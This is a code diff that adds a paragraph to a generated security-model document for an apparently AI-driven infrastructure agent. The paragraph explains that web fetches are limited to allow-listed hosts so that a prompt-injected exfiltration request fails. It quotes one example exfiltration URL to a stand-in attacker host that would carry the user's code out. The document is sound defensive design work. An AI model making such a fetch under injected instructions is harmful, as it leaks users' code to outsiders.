@@ -367,6 +367,13 @@ export function renderSecurityModelDoc(): string {
     "by the action. A Cloud that answers 404 (it has no such route yet) is logged and the run carries on.",
   );
   lines.push("");
+  lines.push(
+    "The agent's web fetch is denied unless the URL's host is on an allow-list: the Terraform and OpenTofu",
+    "registries, the cloud and scanner documentation hosts, and anything the workflow adds with",
+    "`web_fetch_allow`. Web search is off. A refused host is logged, so a prompt-injected fetch of",
+    "`https://attacker.example/?d=<your code>` fails instead of carrying the code out.",
+  );
+  lines.push("");
   lines.push("## Supply chain");
   lines.push("");
   lines.push(
